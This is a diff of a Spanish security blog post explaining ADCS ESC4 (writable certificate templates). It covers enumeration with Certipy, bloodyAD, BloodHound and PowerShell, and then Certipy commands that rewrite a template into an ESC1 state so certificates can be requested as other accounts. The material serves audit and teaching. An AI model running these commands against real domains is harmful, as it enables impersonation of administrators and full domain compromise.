@@ -2,7 +2,7 @@
 title: "ADCS ESC4: permisos de escritura sobre plantillas de certificado"
 date: 2026-12-02T11:15:00+01:00
 description: "ESC4 en ADCS: en qué consiste, cómo se identifica en un dominio, cómo se explota desde Linux y desde Windows, cómo se detecta y un caso de uso completo."
-tags: ["Active Directory", "ADCS", "ESC4", "ESC1", "Kerberos", "PKINIT", "certipy", "bloodyAD", "BloodHound"]
+tags: ["Active Directory", "ADCS", "ESC4", "Kerberos", "PKINIT", "certipy", "bloodyAD", "BloodHound"]
 toc: true
 draft: false
 ---
@@ -11,13 +11,13 @@ draft: false
 
 ## Background
 
-ESC4 es el nombre que recibe, en el catálogo de abusos de ADCS, el control indebido sobre una plantilla de certificado, es decir, que una cuenta sin privilegios pueda modificar el objeto que la define. Forma parte de las ocho técnicas originales, de ESC1 a ESC8, que Will Schroeder y Lee Christensen, de [SpecterOps](https://specterops.io/), publicaron en junio de 2021 en [Certified Pre-Owned](https://specterops.io/research/certified-pre-owned/), donde figura como [*Vulnerable Certificate Template Access Control*](https://docs.specterops.io/ghostpack-docs/Certify.wik-mdx/esc4-vulnerable-certificate-template-access-control). Para entenderla hay que tener claro qué guarda una plantilla y quién puede cambiar ese contenido, que son las dos cosas sobre las que se apoya el abuso.
+ESC4 es el nombre que recibe, en el catálogo de abusos de ADCS, el control indebido sobre una plantilla de certificado, es decir, que una cuenta sin privilegios pueda modificar el objeto que la define. Forma parte de las ocho técnicas originales, de ESC1 a ESC8, que Will Schroeder y Lee Christensen, de [SpecterOps](https://specterops.io/), publicaron en junio de 2021 en [Certified Pre-Owned](https://specterops.io/research/certified-pre-owned/), donde figura como [*Vulnerable Certificate Template Access Control*](https://docs.specterops.io/ghostpack-docs/Certify.wik-mdx/esc4-vulnerable-certificate-template-access-control).
 
 ### Plantillas y permisos de control
 
 Una **plantilla de certificado** es un objeto de Active Directory, de clase `pKICertificateTemplate`, [almacenado en el contenedor](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-wcce/9279abb2-3dfa-4631-845c-43c187ac4b44) `CN=Certificate Templates,CN=Public Key Services,CN=Services,CN=Configuration` del bosque. Sus atributos contienen la configuración que la CA aplica al emitir un certificado de ese tipo, desde los usos que admite hasta el origen del nombre del titular. Como cualquier objeto del directorio, tiene un **descriptor de seguridad** con un propietario y una lista de control de acceso (DACL). En esa lista, el permiso de **inscripción**, o *Enroll*, determina qué cuentas pueden solicitar certificados de la plantilla, y los de **control del objeto**, qué cuentas pueden cambiar su contenido. Estos últimos [son cinco](https://docs.specterops.io/ghostpack-docs/Certify.wik-mdx/esc4-vulnerable-certificate-template-access-control), la propiedad del objeto (*Owner*), el control total (*Full Control*), la escritura de sus atributos (*Write Property*), el cambio de propietario (*Write Owner*) y la modificación de la DACL (*Write Dacl*).
 
-Los cinco llevan al mismo sitio por caminos de distinta longitud, y de cuál tengamos depende cuántos pasos hay que dar antes de poder tocar la configuración.
+Con cualquiera de los cinco se acaba pudiendo modificar la plantilla, aunque con unos se escribe directamente y con otros hay que dar antes algún paso.
 
 | Permiso | Qué concede | Camino hasta modificar la plantilla |
 |---|---|---|
@@ -27,27 +27,29 @@ Los cinco llevan al mismo sitio por caminos de distinta longitud, y de cuál ten
 | Cambio de propietario (`Write Owner`) | Hacerse propietario del objeto | Hacerse propietario, concederse el control total y modificar |
 | Modificación de la DACL (`Write Dacl`) | Añadir y quitar entradas de la DACL | Concederse el control total y modificar |
 
-En la consola de plantillas (`certtmpl.msc`) estos permisos se conceden desde la pestaña de seguridad con dos casillas, "Full Control" y "Write", y la segunda entrega de una vez la escritura de atributos, la modificación de la DACL y el cambio de propietario. Por eso es habitual encontrar los tres juntos, en manos del grupo al que alguien marcó esa casilla sin pensar en todo lo que incluye.
+![Caminos desde cada permiso de control hasta la modificación de la plantilla](esc4-permisos.svg)
+
+En la consola de plantillas (`certtmpl.msc`) estos permisos se conceden desde la pestaña de seguridad con dos casillas, "Full Control" y ["Write"](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-server-2008-R2-and-2008/cc725621%28v=ws.10%29), y la segunda entrega de una vez la escritura de atributos, la modificación de la DACL y el cambio de propietario. Por eso es habitual encontrar los tres juntos, en manos del grupo al que alguien marcó esa casilla sin pensar en todo lo que incluye. El otro origen frecuente es el propietario, porque quien crea una plantilla duplicando otra queda como propietario del objeto, y si lo hizo con una cuenta personal esa cuenta conserva el control aunque nadie se lo haya delegado.
 
 ### Funcionamiento del abuso
 
-Por defecto solo los grupos administrativos, como `Domain Admins` y `Enterprise Admins`, tienen permisos de control sobre las plantillas. ESC4 aparece cuando una delegación concede alguno de ellos a una cuenta o a un grupo sin privilegios. La cuenta que controla la plantilla puede reescribir su configuración hasta dejarla en las condiciones de otra técnica del catálogo, y la más directa es [**ESC1**](https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation), que permite solicitar un certificado a nombre de cualquier cuenta del dominio. ESC1 exige cuatro condiciones en la plantilla, que acepte que el solicitante indique el titular del certificado, que incluya un uso de clave extendido (EKU) válido para autenticarse, como `Client Authentication`, que se emita sin aprobación de un responsable ni firmas autorizadas, y que conceda el derecho de inscripción a la cuenta que hace la solicitud. Con control sobre el objeto, **cada una de esas condiciones es un atributo o una entrada de la DACL que se puede escribir**.
+Por defecto solo los grupos administrativos, como `Domain Admins` y `Enterprise Admins`, tienen permisos de control sobre las plantillas. ESC4 aparece cuando una delegación concede alguno de ellos a una cuenta o a un grupo sin privilegios. La cuenta que controla la plantilla puede reescribir su configuración hasta dejarla en las condiciones de otra técnica del catálogo, y la más directa es [**ESC1**](https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation), que permite solicitar un certificado a nombre de cualquier cuenta del dominio. Exige cuatro condiciones en la plantilla, que acepte que el solicitante indique el titular del certificado, que incluya un uso de clave extendido (EKU) válido para autenticarse, como `Client Authentication`, que se emita sin aprobación de un responsable ni firmas autorizadas, y que conceda el derecho de inscripción a la cuenta que hace la solicitud. Con control sobre el objeto, **cada una de esas condiciones es un atributo o una entrada de la DACL que se puede escribir**.
 
 Por ejemplo, una organización puede tener una plantilla para el inicio de sesión con tarjeta inteligente en la que solo se inscriben los administradores, y delegar su mantenimiento en el equipo que gestiona la PKI con un permiso de control total. Tal como está, la plantilla es segura, porque construye el titular del certificado a partir de la cuenta que lo solicita y solo los administradores pueden pedirlo. Pero cualquier miembro de ese equipo puede activar la opción de indicar el titular en la solicitud, concederse el derecho de inscripción y pedir un certificado a nombre de un administrador del dominio. **El fallo de configuración lo introduce la propia cuenta que tiene permiso para escribir en la plantilla**.
 
-Fuera de Active Directory, la situación equivalente es la de un usuario de Linux que está fuera de `sudoers` pero tiene permiso de escritura sobre ese fichero (o sobre alguno de `/etc/sudoers.d/`). Tal como está el sistema ese usuario carece de cualquier privilegio de root, pero le basta con añadir una línea con su nombre para tenerlos todos, y con borrarla después para dejarlo como estaba. ESC4 es esa misma situación, con la plantilla en el papel del fichero y el certificado a nombre de un administrador en el papel de la sesión de root.
+Es lo mismo que le pasa a un usuario de Linux que está fuera de `sudoers` pero puede escribir en ese fichero (o en alguno de `/etc/sudoers.d/`): tal como está el sistema no puede ejecutar nada como root, pero le basta con añadirse una línea para poder hacerlo todo, y con borrarla después para que nadie note la diferencia.
 
 ![Cadena de ESC4: la cuenta escribe en la plantilla, pide un certificado a nombre de otra cuenta y se autentica con él como esa cuenta](esc4-cadena.svg)
 
-Paso a paso, la cuenta empieza por **escribir en la plantilla** lo que le falta (lo habitual es activar el indicador que deja elegir el titular y concederse la inscripción), y a continuación **solicita a la CA un certificado** indicando como titular la cuenta que quiere suplantar. La CA, que aplica la configuración que la plantilla tiene en ese momento en el directorio, acepta ese titular y emite el certificado. Con él, la cuenta **se autentica ante el KDC mediante PKINIT** y recibe un TGT de la cuenta suplantada, con todos sus grupos y privilegios. Queda un último paso, opcional para un atacante y obligatorio en una auditoría, que es **devolver la plantilla a su estado original**.
+Paso a paso, la cuenta empieza por **escribir en la plantilla** lo que le falta (lo habitual es activar el indicador que deja elegir el titular y concederse la inscripción), y a continuación **solicita a la CA un certificado** indicando como titular la cuenta que quiere suplantar. La CA, que aplica la configuración que la plantilla tiene en ese momento en el directorio, acepta ese titular y emite el certificado. Con él, la cuenta **se autentica ante el KDC mediante PKINIT** y recibe un TGT de la cuenta suplantada, con todos sus grupos y privilegios. Al terminar toca **devolver la plantilla a su estado original**, que en una auditoría va siempre incluido.
 
 ![Flujo de ESC4: modificación de la plantilla en el directorio, solicitud del certificado a la CA, autenticación por PKINIT ante el KDC y restauración de la plantilla](esc4-flujo.svg)
 
-ESC1 es el destino más directo, aunque con el mismo control la plantilla se puede llevar a las condiciones de otras técnicas (añadirle una política de emisión vinculada a un grupo la deja en las de [ESC13](https://ciberguenzas.github.io/posts/adcs-esc13/), por ejemplo). El resto del artículo sigue el camino hacia ESC1, que es el que da acceso a cualquier cuenta.
+Con el mismo control la plantilla se puede llevar también a otras configuraciones (si le añadimos una política de emisión vinculada a un grupo, por ejemplo, queda en las condiciones que contamos en [ADCS ESC13](https://ciberguenzas.github.io/posts/adcs-esc13/)), pero dejar que el solicitante elija el titular es el camino más corto y el que da acceso a cualquier cuenta.
 
 ### Atributos implicados
 
-En el directorio, las condiciones de ESC1 se corresponden con atributos de la plantilla (la de la aprobación y las firmas ocupa dos), y son justo los atributos que después vamos a leer para valorar la plantilla y a escribir para modificarla.
+En el directorio, esas cuatro condiciones se corresponden con atributos de la plantilla (la de la aprobación y las firmas ocupa dos), y son justo los atributos que después vamos a leer para valorar la plantilla y a escribir para modificarla.
 
 | Condición | Atributo | Valor que la cumple |
 |---|---|---|
@@ -59,7 +61,7 @@ En el directorio, las condiciones de ESC1 se corresponden con atributos de la pl
 
 ## Condiciones necesarias
 
-Con lo anterior ya se puede concretar qué tiene que darse en un dominio para que ESC4 sea posible. A diferencia de lo que ocurre con la configuración de la plantilla (que es justo lo que vamos a cambiar), estas condiciones quedan fuera de nuestro alcance y tienen que cumplirse **todas a la vez**.
+Las cuatro condiciones anteriores las podemos escribir nosotros, así que lo que de verdad tiene que darse en un dominio para que ESC4 funcione es otra cosa, y tiene que darse **todo a la vez**.
 
 | Condición | Por qué hace falta | Dónde se comprueba |
 |---|---|---|
@@ -72,34 +74,32 @@ Las dos últimas casi siempre se dan por supuestas, porque de serie cualquier us
 
 En cambio, **la plantilla no tiene que ser vulnerable de antemano en ningún otro sentido**. Da igual que exija aprobación, que le falte un EKU de autenticación o que solo los administradores puedan inscribirse, porque todo eso son atributos que el permiso de control deja reescribir. La excepción son los permisos de escritura limitados a un atributo concreto (el de `msPKI-Certificate-Name-Flag`, por ejemplo), con los que el abuso solo es posible si el resto de la configuración ya encaja.
 
-En cuanto al alcance, el certificado se puede pedir a nombre de **cualquier cuenta del dominio**, de usuario o de equipo, de modo que en la práctica ESC4 sobre una plantilla publicada equivale al compromiso del dominio. Por eso BloodHound dibuja esta relación hasta el nodo del dominio.
+En cuanto al alcance, el certificado se puede pedir a nombre de **cualquier cuenta**, de usuario o de equipo y de cualquier dominio del bosque (las plantillas y la CA son comunes a todos), de modo que en la práctica ESC4 sobre una plantilla publicada equivale al compromiso del dominio. Por eso BloodHound dibuja esta relación hasta el nodo del dominio.
 
 ## Herramientas
 
-Las herramientas que aparecen en el resto del artículo son las habituales de cualquier auditoría de ADCS, repartidas entre Linux y Windows.
+Todo se puede hacer con Certipy y `bloodyAD` desde Linux o con Certify y Rubeus desde Windows, que son las que siguen mantenidas a día de hoy. Las guías más antiguas hacen estos mismos cambios con PowerView, StandIn o modifyCertTemplate, que llevan años sin actualizarse, y por eso aquí se quedan fuera.
 
 | Herramienta | Plataforma | Uso en este artículo |
 |---|---|---|
 | [Certipy](https://github.com/ly4k/Certipy) | Linux | Enumerar ADCS, modificar y restaurar la plantilla, solicitar el certificado y autenticarse con él |
 | [bloodyAD](https://github.com/CravateRouge/bloodyAD) | Linux | Consultar los permisos efectivos y escribir atributos, propietario y DACL por LDAP |
-| [modifyCertTemplate](https://github.com/fortalice/modifyCertTemplate) | Linux | Consultar la DACL de la plantilla y modificar sus atributos conservando el resto de indicadores |
 | [Impacket](https://github.com/fortra/impacket) | Linux | Solicitar tickets de Kerberos y utilizar el ticket obtenido |
 | [BloodHound](https://bloodhound.specterops.io/) | Cualquiera | Representar en un grafo el camino entre la cuenta y el dominio |
 | [RustHound-CE](https://github.com/g0h4n/RustHound-CE) | Linux | Recoger los datos del dominio para BloodHound, incluidos los de ADCS |
 | [SharpHound](https://bloodhound.specterops.io/collect-data/ce-collection/sharphound-flags) | Windows | Recoger los datos del dominio para BloodHound, incluidos los de ADCS |
 | [Certify](https://github.com/GhostPack/Certify) | Windows | Enumerar ADCS, modificar la plantilla y solicitar el certificado |
 | [Rubeus](https://github.com/GhostPack/Rubeus) | Windows | Solicitar el TGT con el certificado |
-| [StandIn](https://github.com/FuzzySecurity/StandIn) | Windows | Modificar los atributos, los permisos y el propietario de la plantilla |
-| [PowerView](https://github.com/PowerShellMafia/PowerSploit) | Windows | Leer la DACL de la plantilla y escribir sus atributos y entradas |
-| Módulo de Active Directory de PowerShell | Windows | Consultar los objetos del directorio |
+| [Locksmith](https://github.com/jakehildreth/Locksmith) | Windows | Auditar las plantillas de todo el dominio |
+| PowerShell (módulo de Active Directory y ADSI) | Windows | Leer y modificar la plantilla sin herramientas externas |
 
 {{< nota >}}
-**NOTA**: El subcomando `template` de Certipy cambió de opciones en la versión 5. Lo que en la 4.X era `-save-old` y `-configuration` ahora es `-write-default-configuration`, `-write-configuration` y `-save-configuration`, y los comandos de este artículo son los de la versión 5.
+**NOTA**: El subcomando `template` de Certipy cambió de opciones en la versión 5 (lo que en la 4.X era `-save-old` y `-configuration` ahora es `-write-default-configuration`, `-write-configuration` y `-save-configuration`), así que muchas guías publicadas ya no sirven tal cual. Los comandos de este artículo son los de la versión 5. En Kali el paquete de Certipy instala el comando `certipy-ad` (fuera de Kali se llama `certipy`) y el de bloodyAD instala `bloodyad`, en minúsculas (`bloodyAD` es el nombre que queda al instalarlo con `pipx`). RustHound-CE no está en los repositorios de Kali y se instala con `cargo install rusthound-ce`.
 {{< /nota >}}
 
 ### Dominios con NTLM deshabilitado
 
-Casi todos los comandos que siguen admiten dos formas de autenticación, con usuario y contraseña o con un ticket de Kerberos. La segunda es obligatoria cuando el dominio tiene **NTLM deshabilitado**, y en ese caso lo primero es pedir el TGT de la cuenta con `impacket-getTGT`, que lo guarda en `[USUARIO].ccache` (en el directorio de trabajo). A partir de ahí las herramientas lo leen de la variable de entorno `KRB5CCNAME` cuando se lanzan con su opción de Kerberos, que en casi todas es `-k`.
+Casi todos los comandos admiten dos formas de autenticación, con usuario y contraseña o con un ticket de Kerberos, y la segunda es la única que funciona cuando el dominio tiene **NTLM deshabilitado**. En ese caso lo primero es pedir el TGT de la cuenta con `impacket-getTGT`, que lo guarda en `[USUARIO].ccache` (en el directorio de trabajo), y a partir de ahí las herramientas lo leen de la variable de entorno `KRB5CCNAME` cuando se lanzan con su opción de Kerberos, que casi siempre es `-k`.
 
 ```bash
 impacket-getTGT [DOMINIO]/[USUARIO]:[PASSWORD]
@@ -119,7 +119,7 @@ Sabiendo qué condiciones tienen que cumplirse, identificar ESC4 es responder a 
 
 ### Enumeración con Certipy
 
-La vía más rápida es **Certipy**, porque con un solo comando recorre las CA y las plantillas del dominio y marca las que tienen alguna debilidad. Al subcomando `find` le pasamos el usuario y la contraseña (`-u` y `-p`) y la dirección del DC (`-dc-ip`), y con `-vulnerable` y `-stdout` le pedimos que se quede con las plantillas vulnerables y que las muestre por pantalla.
+El punto de partida es el mismo `certipy-ad find` que usamos en [ADCS ESC13](https://ciberguenzas.github.io/posts/adcs-esc13/), que recorre las CA y las plantillas del dominio y, con `-vulnerable` y `-stdout`, se queda con las que tienen alguna debilidad y las muestra por pantalla. Le pasamos el usuario y la contraseña (`-u` y `-p`) y la dirección del DC (`-dc-ip`).
 
 ```bash
 certipy-ad find -u [USUARIO]@[DOMINIO] -p [PASSWORD] -dc-ip [IP_DC] -vulnerable -stdout
@@ -139,13 +139,15 @@ Cuando la cuenta tiene control sobre una plantilla, el bloque de esa plantilla t
 | Control total | `Full Control Principals` |
 | Cambio de propietario | `Write Owner Principals` |
 | Modificación de la DACL | `Write Dacl Principals` |
-| Escritura de atributos | `Write Property` seguido del alcance (`Write Property Enroll`, por ejemplo) |
+| Escritura de atributos | `Write Property` seguido del derecho extendido que esa cuenta tiene además (`Write Property Enroll`, por ejemplo) |
 
-Hay que tener presente que **Certipy evalúa ESC4 desde el punto de vista de la cuenta con la que se lanza** y solo marca la plantilla cuando es esa cuenta (o uno de sus grupos) la que tiene el permiso, de modo que con cualquier otra `-vulnerable` la deja fuera aunque la delegación exista. Para revisar un dominio con independencia de la cuenta hay que lanzar `find` sin `-vulnerable` y leer el bloque `Object Control Permissions` de cada plantilla publicada en busca de cualquier nombre que no sea un grupo de administración, y aun así conviene contrastarlo con otra herramienta. En la versión 5.0.4 (y la 5.1.0 se comporta igual), ese bloque solo lista los permisos de escritura de una cuenta o de un grupo cuando tiene además algún derecho extendido sobre la plantilla (el de inscripción, por ejemplo) y pasa por alto los que están limitados a un atributo concreto, así que **una delegación de escritura puede existir sin aparecer en él**.
+Esa marca tiene truco, porque **Certipy evalúa ESC4 para la cuenta con la que lo lanzamos**: si el permiso lo tiene otra (la del equipo de soporte, por ejemplo, y nosotros hemos entrado con la de un usuario cualquiera), `-vulnerable` deja la plantilla fuera aunque la delegación exista. Para revisar el dominio entero hay que lanzar `find` sin `-vulnerable` y leer el bloque `Object Control Permissions` de cada plantilla publicada, buscando cualquier nombre que no sea un grupo de administración.
+
+Y ni siquiera así está todo, porque ese bloque tiene un punto ciego (comprobado en el código de las versiones 5.0.4 y 5.1.0, y [reportado](https://github.com/ly4k/Certipy/issues/353) también por otros usuarios): el control total sale siempre, pero los permisos de escritura de una cuenta o de un grupo solo se listan cuando además tiene algún derecho extendido sobre la plantilla, como el de inscripción. Un grupo al que se le dio la escritura con la casilla "Write" pero que no puede inscribirse **tiene la plantilla en sus manos y no aparece en la salida**. Tampoco aparecen las escrituras limitadas a un atributo concreto, y las entradas de denegación no se tienen en cuenta. Por eso merece la pena contrastar siempre con alguna de las herramientas que siguen.
 
 ### Permisos efectivos con bloodyAD
 
-La forma más fiable de saber qué puede hacer una cuenta es preguntárselo al propio DC, y eso es lo que hace `bloodyAD` con `get writable`, que lista los objetos del directorio sobre los que la cuenta autenticada tiene algún permiso de escritura. La respuesta la calcula el controlador de dominio para esa cuenta (con todos sus grupos, incluidos los anidados y los de otros dominios), y por eso recoge permisos que las herramientas que interpretan la DACL por su cuenta pueden pasar por alto. Hace falta la versión 2.5.1 o una posterior, que es la que incluye en la búsqueda la partición de configuración (donde están las plantillas), porque las anteriores se limitan a la del dominio.
+La forma más fiable de saber qué puede escribir la cuenta con la que estamos es preguntárselo al propio DC, y eso es lo que hace `bloodyAD` con `get writable`, que lista los objetos del directorio sobre los que la cuenta autenticada tiene algún permiso de escritura. La respuesta la calcula el controlador de dominio para esa cuenta (con todos sus grupos, incluidos los anidados y los de otros dominios, y con las denegaciones ya aplicadas), y por eso recoge permisos que las herramientas que interpretan la DACL por su cuenta pueden pasar por alto. Hace falta la versión 2.5.1 o una posterior, que es la que incluye en la búsqueda la partición de configuración (donde están las plantillas), porque las anteriores se limitan a la del dominio.
 
 ```bash
 bloodyAD --host [FQDN_DC] -d [DOMINIO] -u [USUARIO] -p [PASSWORD] get writable
@@ -159,7 +161,7 @@ bloodyAD --host [FQDN_DC] -d [DOMINIO] -u [USUARIO] -p [PASSWORD] get writable -
 
 ### Enumeración con BloodHound
 
-Certipy y `bloodyAD` responden por la cuenta con la que se lanzan, y **BloodHound** es el que responde por todas a la vez, porque calcula la relación [`ADCSESC4`](https://bloodhound.specterops.io/resources/edges/adcs-esc4) para cada cuenta del dominio que cumple las condiciones. Antes hay que recoger los datos, y aquí importa **con qué colector se hace**, ya que BloodHound solo calcula la relación si la recogida incluye los objetos de ADCS. `bloodhound-ce-python` carece de un método de recogida para ADCS en el momento de escribir esto, así que desde Linux el colector es `rusthound-ce`, que recibe el dominio en `-d`, la cuenta en `-u` y `-p` y la dirección del DC en `-i`, y empaqueta el resultado con `--zip`.
+Certipy y `bloodyAD` responden por la cuenta con la que se lanzan, y **BloodHound** es el que responde por todas a la vez, porque calcula la relación [`ADCSESC4`](https://bloodhound.specterops.io/resources/edges/adcs-esc4) para cada cuenta del dominio que cumple las condiciones. Antes hay que recoger los datos con un colector que incluya los objetos de ADCS, y aquí vale lo que contamos en [ADCS ESC13](https://ciberguenzas.github.io/posts/adcs-esc13/): `bloodhound-ce-python` no los recoge, así que desde Linux usamos `rusthound-ce` (el dominio en `-d`, la cuenta en `-u` y `-p`, la dirección del DC en `-i` y `--zip` para empaquetar el resultado).
 
 ```bash
 rusthound-ce -d [DOMINIO] -u [USUARIO]@[DOMINIO] -p [PASSWORD] -i [IP_DC] --zip
@@ -214,7 +216,7 @@ $ConfigNC = (Get-ADRootDSE).configurationNamingContext
 $TemplateContainer = "CN=Certificate Templates,CN=Public Key Services,CN=Services,$ConfigNC"
 ```
 
-El descriptor de una plantilla tiene dos partes que interesan, el propietario y la lista de entradas.
+Del descriptor de la plantilla nos interesan el propietario y la lista de entradas.
 
 ```powershell
 $sd = (Get-ADObject "CN=[PLANTILLA],$TemplateContainer" -Properties nTSecurityDescriptor).nTSecurityDescriptor
@@ -222,11 +224,7 @@ $sd.Owner
 $sd.Access
 ```
 
-En la lista, cada entrada tiene la cuenta o el grupo en `IdentityReference` y el permiso en `ActiveDirectoryRights`, y las que conceden control son las de tipo `Allow` cuyo permiso incluye `GenericAll`, `WriteOwner`, `WriteDacl`, `GenericWrite` o `WriteProperty`. En las de `WriteProperty` hay que mirar además el campo `ObjectType`, que a ceros significa todos los atributos y con cualquier otro valor limita la escritura al atributo (o al conjunto de atributos) que identifica ese GUID. Esa comprobación importa, porque una escritura limitada a un atributo ajeno a las condiciones (`msPKI-OID-User-Notice`, por ejemplo) no sirve para nada. Con PowerView, la misma lectura cabe en una línea que deja solo las entradas de escritura.
-
-```powershell
-Get-DomainObjectAcl -SearchBase "CN=[PLANTILLA],CN=Certificate Templates,CN=Public Key Services,CN=Services,CN=Configuration,[DN_BOSQUE]" | ? {$_.ActiveDirectoryRights -like '*Write*'} | Select-Object SecurityIdentifier,ActiveDirectoryRights
-```
+En la lista, cada entrada tiene la cuenta o el grupo en `IdentityReference` y el permiso en `ActiveDirectoryRights`, y las que conceden control son las de tipo `Allow` cuyo permiso incluye `GenericAll`, `WriteOwner`, `WriteDacl`, `GenericWrite` o `WriteProperty`. En las de `WriteProperty` hay que mirar además el campo `ObjectType`, que a ceros significa todos los atributos y con cualquier otro valor limita la escritura al atributo (o al conjunto de atributos) que identifica ese GUID. Esa comprobación importa, porque una escritura limitada a un atributo ajeno a las condiciones (`msPKI-OID-User-Notice`, por ejemplo) no sirve para nada.
 
 Para auditar un dominio completo sin recorrer las plantillas una a una está [Locksmith](https://github.com/jakehildreth/Locksmith), un módulo de PowerShell que audita ADCS entero y que admite `ESC4` entre los análisis de su parámetro `-Scans` (necesita un equipo unido al dominio con los módulos `ActiveDirectory` y `ServerManager`).
 
@@ -234,8 +232,6 @@ Para auditar un dominio completo sin recorrer las plantillas una a una está [Lo
 Install-Module -Name Locksmith -Scope CurrentUser
 Invoke-Locksmith -Scans ESC4
 ```
-
-La otra opción es [PSPKIAudit](https://github.com/GhostPack/PSPKIAudit), cuyo `Invoke-PKIAudit` revisa los permisos y la configuración de cada plantilla publicada.
 
 ### Enumeración por LDAP desde Linux
 
@@ -245,15 +241,9 @@ La misma lectura se puede hacer desde Linux con `bloodyAD`, cuyo subcomando `get
 bloodyAD --host [FQDN_DC] -d [DOMINIO] -u [USUARIO] -p [PASSWORD] get object '[DN_PLANTILLA]' --attr nTSecurityDescriptor --resolve-sd
 ```
 
-La alternativa es `modifyCertTemplate`, una herramienta escrita justo para este caso, que con `-get-acl` lista las entradas de la DACL de la plantilla e indica a qué atributo se aplica cada `Write Property` (con un ticket de Kerberos, `-k -no-pass` ocupa el lugar de la contraseña).
-
-```bash
-python3 modifyCertTemplate.py -template [PLANTILLA] -get-acl -dc-ip [IP_DC] [DOMINIO]/[USUARIO]:[PASSWORD]
-```
-
 ### Valoración de la plantilla
 
-Encontrar el permiso es solo la mitad del trabajo, porque antes de escribir nada conviene saber **cuánto le falta a la plantilla** para cumplir las condiciones de ESC1, que es lo que determina qué atributos vamos a tocar. La configuración completa la da el mismo `certipy-ad find`, esta vez sin `-vulnerable` y recortado con `grep` a las líneas de la plantilla.
+Con el permiso localizado, antes de escribir nada toca mirar **cuánto le falta a la plantilla** para cumplir las cuatro condiciones del Background, porque de eso depende qué atributos vamos a tocar. La configuración completa la da el mismo `certipy-ad find`, esta vez sin `-vulnerable` y recortado con `grep` a las líneas de la plantilla.
 
 ```bash
 certipy-ad find -u [USUARIO]@[DOMINIO] -p [PASSWORD] -dc-ip [IP_DC] -stdout | grep -A 45 'Template Name.*[PLANTILLA]'
@@ -273,11 +263,11 @@ De ese bloque interesan además `Validity Period`, que es el tiempo durante el q
 
 ## Explotación desde Linux
 
-Con la plantilla localizada y valorada, la explotación consiste en **dejar la plantilla en las condiciones de ESC1**, **pedir el certificado a nombre de otra cuenta** e **iniciar sesión con él**, y termina con un cuarto paso que en una auditoría es tan importante como los otros tres, **restaurar la plantilla**. Para el primero hay dos caminos, el automático de Certipy, que sobrescribe la plantilla entera, y el manual, que cambia solo los atributos que hacen falta.
+A partir de aquí el trabajo es el que adelantaba el Background: **modificar la plantilla**, **pedir el certificado a nombre de otra cuenta**, **iniciar sesión con él** y **dejar la plantilla como estaba**. Para lo primero hay dos caminos, el automático de Certipy, que sobrescribe la plantilla entera, y el manual, que cambia solo los atributos que hacen falta.
 
 ### Copia de la configuración original
 
-Antes de escribir guardamos la configuración de la plantilla, que es lo que después nos permitirá dejarla como estaba. El subcomando `template` de Certipy la vuelca en un fichero JSON con `-save-configuration` (añade la extensión `.json` al nombre que le demos), y se autentica igual que `find`.
+Antes de escribir guardamos la configuración de la plantilla, que es lo que después nos permitirá dejarla como estaba. El subcomando `template` de Certipy la vuelca en un fichero JSON con `-save-configuration` (añade la extensión `.json` al nombre que le demos), y se autentica igual que `find`. En `-template` va el nombre de la plantilla tal como lo muestra `Template Name`, respetando mayúsculas y minúsculas.
 
 ```bash
 certipy-ad template -u [USUARIO]@[DOMINIO] -p [PASSWORD] -dc-ip [IP_DC] -template [PLANTILLA] -save-configuration [PLANTILLA]-original
@@ -291,7 +281,7 @@ bloodyAD --host [FQDN_DC] -d [DOMINIO] -u [USUARIO] -p [PASSWORD] get object '[D
 
 ### Modificación con Certipy
 
-El camino automático es la opción `-write-default-configuration` del subcomando `template`, que sustituye la configuración de la plantilla por una preparada para ESC1.
+El camino automático es la opción `-write-default-configuration` del subcomando `template`, que sustituye la configuración de la plantilla por una que ya las cumple todas.
 
 ```bash
 certipy-ad template -u [USUARIO]@[DOMINIO] -p [PASSWORD] -dc-ip [IP_DC] -template [PLANTILLA] -write-default-configuration
@@ -303,9 +293,9 @@ Con un ticket de Kerberos, las opciones son las mismas que en `find`.
 KRB5CCNAME=[USUARIO].ccache certipy-ad template -k -target [FQDN_DC] -dc-host [FQDN_DC] -dc-ip [IP_DC] -template [PLANTILLA] -write-default-configuration
 ```
 
-Antes de escribir, Certipy guarda la configuración actual en `[PLANTILLA].json`, muestra la lista de cambios y pide confirmación (`-force` la omite). Lo que escribe es una plantilla nueva sobre la existente: activa `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` como único indicador del nombre, deja `Client Authentication` como único EKU, quita la aprobación y las firmas, fija la validez en un año y **sustituye la DACL completa** por una que concede el control total (y con él la inscripción) a `Authenticated Users`. Es la forma más cómoda de hacerlo y también la más agresiva, y conviene conocer tres consecuencias antes de usarla.
+Antes de escribir, Certipy guarda la configuración actual en `[PLANTILLA].json`, muestra la lista de cambios y pide confirmación (`-force` la omite). Lo que escribe es prácticamente una plantilla nueva encima de la que había: deja `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` como único indicador del nombre y `Client Authentication` como único EKU, quita la aprobación y las firmas, fija la validez en un año y **sustituye la DACL completa** por una que da el control total (y con él la inscripción) a `Authenticated Users`.
 
-La primera es que, mientras la plantilla esté así, **cualquier cuenta del dominio puede hacer lo mismo que nosotros**, porque el control total lo recibe todo usuario autenticado. Desde la versión 5.1.0 la opción admite un SID (`-write-default-configuration [SID_USUARIO]`) que limita ese control a una cuenta y deja a `Authenticated Users` solo la lectura, con la advertencia de que si el SID es de una cuenta que no controlamos perdemos la posibilidad de restaurar. La segunda es que la plantilla deja de funcionar para sus usuarios legítimos mientras dura la modificación, ya que desaparecen sus EKU, sus indicadores y los permisos de inscripción originales. La tercera es que todos los cambios viajan en una única operación de escritura que incluye la DACL, de modo que con un permiso que solo alcanza a los atributos la operación falla entera y hay que ir por el camino manual.
